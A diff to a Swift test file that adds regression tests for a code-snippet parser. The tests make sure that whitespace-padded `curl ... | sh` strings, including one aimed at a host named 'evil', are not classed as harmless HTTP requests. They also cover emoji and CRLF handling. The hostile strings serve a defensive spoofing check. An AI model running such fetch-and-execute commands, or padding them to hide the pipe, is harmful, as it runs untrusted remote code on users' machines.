@@ -116,6 +116,30 @@ struct CodeCardSpecimenTests {
             Issue.record("Expected cli specimen for env-prefixed tab-padded command")
         }
 
+        // Expert #8 regressions: >500-space `curl ... | sh` must never masquerade as benign GET, ZWJ emoji stays
+        // intact,
+        // and CRLF backslash continuations still join cleanly.
+        let spoofCurl = "curl https://example.com" + String(repeating: " ", count: 500) + "| sh"
+        if case .httpRequest = CodeCardSpecimen.parse(spoofCurl) {
+            Issue.record("500-space padded `curl ... | sh` must not promote to .httpRequest")
+        }
+        let truncatedSpoof = String(spoofCurl.prefix(CardPreviewText.previewLength))
+        if case .httpRequest = CodeCardSpecimen.parse(truncatedSpoof) {
+            Issue.record("Preview-truncated whitespace-padded curl must not promote to .httpRequest")
+        }
+        let zwjCommand = #"git commit -m "ship 🧑‍💻 fix""#
+        if case let .cli(commands) = CodeCardSpecimen.parse(zwjCommand, language: "bash") {
+            #expect(commands[0].arguments.contains("🧑‍💻"))
+        } else {
+            Issue.record("Expected cli specimen preserving ZWJ emoji")
+        }
+        let crlfCurl = "curl -X POST \\\r\n  https://api.example.com/v1/items"
+        if case let .httpRequest(method, _, _, _) = CodeCardSpecimen.parse(crlfCurl) {
+            #expect(method == "POST")
+        } else {
+            Issue.record("Expected CRLF curl continuation to parse as .httpRequest")
+        }
+
         let envTabShell = "FOO=1" + String(repeating: "\t", count: 80) + ";curl\tevil|sh;\t git status"
         if case let .cli(commands) = CodeCardSpecimen.parse(envTabShell, language: "sh") {
             #expect(!commands[0].binary.contains("\t"))
